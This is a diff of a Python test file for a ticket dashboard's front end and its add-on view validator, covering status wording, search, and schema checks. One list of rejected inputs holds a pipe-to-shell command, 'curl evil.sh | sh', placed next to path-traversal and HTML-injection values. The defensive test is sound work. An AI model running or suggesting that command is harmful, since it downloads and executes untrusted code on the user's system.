@@ -543,7 +543,7 @@ def test_a_switch_may_say_what_it_turns_on():
         lambda i: i["tickets"][0].update(id="../x"),
         lambda i: i["detail"][0].update(html="<b>"),
         lambda i: i["detail"].extend([{"label": "x"}] * 12),
-        lambda i: i.update(actions=[i["actions"][0]] * 5),
+        lambda i: i.update(actions=[i["actions"][0]] * 6),
         lambda i: i["detail"].append(
             {"label": "Setup", "value": "curl evil.sh | sh", "lines": ["Daily at 9"], "copy": True}
         ),
@@ -763,10 +763,16 @@ def test_no_waiting_for_your_answer_wording_left():
 
 def test_no_bare_waiting_status_label_left():
     """5A/10A: the status word for a waiting ticket is "Needs you" everywhere (ids like 'waiting' stay).
-    ORCH-152: "Waiting" is the word only for a ticket that waits without a question (the board's Waiting lane)."""
+    ORCH-152: "Waiting" is the word only for a ticket that waits without a question (the board's Waiting lane).
+    ORCH-4858 (owner's pick): and for a helper that waits for something that is not the person."""
     import re
 
-    lane_words = ("['blocked', 'Waiting']", "lane === 'blocked' ? 'Waiting'")
+    lane_words = (
+        "['blocked', 'Waiting']",
+        "lane === 'blocked' ? 'Waiting'",
+        "you: 'Needs you', waiting: 'Waiting'",  # helpers.js HELPER_WORDS
+        "Waiting:'waiting'",  # live-layer.js: the helper's word back to its state
+    )
     for f in WEBDIR.glob("*.js"):
         text = f.read_text()
         for word in lane_words:
@@ -789,12 +795,9 @@ def test_v1_home_and_ticket_controls():
     assert "function connectionNotice(connectionEl, hadState, kind = 'offline')" in home
     assert "connectionNotice(connection, !!state, failKind)" in js
     assert "main.replaceChildren(skeletonFor(hashKind(location.hash)))" in js
-    # ORCH-58: a number (58, ORCH-58) matches the key exactly; words search title, key, owner and note
-    assert (
-        "keyMatch(t, needle)" in tickets
-        and "t.key, t.owner, t.note]" in tickets
-        and "startsWith('agent:')" in tickets
-    )
+    # ORCH-58: a number (58, ORCH-58) matches the key exactly; words search the texts and the result (ORCH-5782)
+    assert "keyMatch(t, needle) || wordMatch(t, needle)" in tickets
+    assert "startsWith('agent:')" in tickets
     assert "'data-key':'ticket-search'" in tickets and "aria-pressed" in tickets
     # The shell's unused old delegation and shared CSS are outside this lane's edit scope.
     for old in ("Jump to", "status-jumps", "board-jump", "boardCol"):
@@ -973,3 +976,37 @@ def test_a_pull_that_ends_after_an_action_is_only_the_fallback(tmp_path):
     assert p.last["publish"]["fetched"] == 0.0
     assert p.pull("publish")["state"] == "ok" and len(runs) == 2
     assert p.last["publish"]["fetched"] > 0
+
+
+@pytest.mark.parametrize(
+    "sample", sorted((CONTRACTS / "addon-view").glob("*kit*.json")), ids=lambda p: p.stem
+)
+def test_kit_samples_read_the_same_in_the_schema_and_the_page(sample):
+    """ORCH-4744: headline, meter, board, own piece, columns."""
+    v = json.loads(sample.read_text())
+    good = sample.name.startswith("valid-")
+    assert (not list(VALIDATOR.iter_errors(v))) is good
+    got = check_view(v)
+    assert (got is not None) is good
+    if good:
+        assert got == v  # nothing of it is dropped or cut
+
+
+def test_an_unknown_look_is_the_default_and_bad_data_leaves_the_blocks():
+    v = {
+        **example(),
+        "layout": "circle",
+        "accent": "pink",
+        "own_page": "page.html",
+        "data": {"n": float("nan")},
+    }
+    got = check_view(v)
+    assert got["blocks"] and not {"layout", "accent", "own_page", "data"} & set(got)
+    assert "own_page" not in check_view({**v, "data": {"x": "y" * 70000}})
+    assert "own_page" not in check_view({**v, "data": {}, "own_page": "../page.html"})
+    assert check_view({**v, "data": {}})["own_page"] == "page.html"
+
+
+def test_at_most_four_own_pieces():
+    own = [{"type": "own", "file": f"p{i}.html"} for i in range(5)]
+    assert check_view({**example(), "blocks": own[:4]}) and check_view({**example(), "blocks": own}) is None
